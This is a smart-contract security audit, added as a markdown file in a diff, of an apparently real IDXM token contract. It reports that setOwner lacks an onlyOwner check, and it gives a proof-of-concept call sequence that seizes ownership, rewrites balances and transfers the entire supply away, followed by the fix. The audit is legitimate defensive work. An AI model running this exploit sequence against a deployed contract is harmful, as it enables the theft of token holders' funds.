@@ -1,0 +1,61 @@
+# Access Control Analysis
+
+## Critical Access Control Issue
+
+### 1. `setOwner` function (Owned contract, lines 33-36)
+
+```solidity
+function setOwner(address _owner) returns (bool success) {
+    owner = _owner;
+    return true;
+}
+```
+
+**Vulnerability**: The `setOwner` function lacks any access control modifier (such as `onlyOwner`). Any external account can call this function and set themselves as the owner of the contract.
+
+**Impact**: This is a **critical** vulnerability because:
+- Any attacker can call `setOwner(attackerAddress)` to take ownership of the contract.
+- Once the attacker has ownership, they gain access to all `onlyOwner`-protected functions, including:
+  - `uploadBalances(...)` — which can arbitrarily rewrite balances of any address (as long as `balancesLocked == false`), potentially draining or minting tokens.
+  - `lockBalances()` — to permanently lock balances at malicious values.
+  - `setExportFee(...)` — to manipulate fees.
+  - `setHoldingPeriod(...)` — to alter holding periods.
+  - `unlockToken()` — to enable transfers.
+
+**Proof of Concept**:
+```solidity
+// Step 1: Attacker calls setOwner to hijack ownership
+IDXM(idxmAddress).setOwner(attackerAddress);
+// Now msg.sender == owner check passes for attacker
+
+// Step 2: Attacker uploads malicious balances (if balancesLocked is still false)
+address[] memory addrs = new address[](1);
+uint256[] memory bals = new uint256[](1);
+addrs[0] = attackerAddress;
+bals[0] = 200000000000; // entire totalSupply
+IDXM(idxmAddress).uploadBalances(addrs, bals);
+
+// Step 3: Unlock tokens to allow transfer out
+IDXM(idxmAddress).unlockToken();
+
+// Step 4: Transfer the stolen tokens away
+IDXM(idxmAddress).transfer(otherAddress, 200000000000);
+```
+
+**Fix**: Add the `onlyOwner` modifier:
+```solidity
+function setOwner(address _owner) onlyOwner returns (bool success) {
+    owner = _owner;
+    return true;
+}
+```
+
+---
+
+## Summary
+
+| Function | Line | Severity | Issue |
+|----------|------|----------|-------|
+| `setOwner` | 33-36 (Owned) | **Critical** | Missing `onlyOwner` modifier — anyone can become owner and gain full administrative control of the IDXM token contract. |
+
+All other privileged functions (`uploadBalances`, `lockBalances`, `setExportFee`, `setHoldingPeriod`, `unlockToken`) correctly use the `onlyOwner` modifier, but they are all rendered unsafe by the broken `setOwner` function.
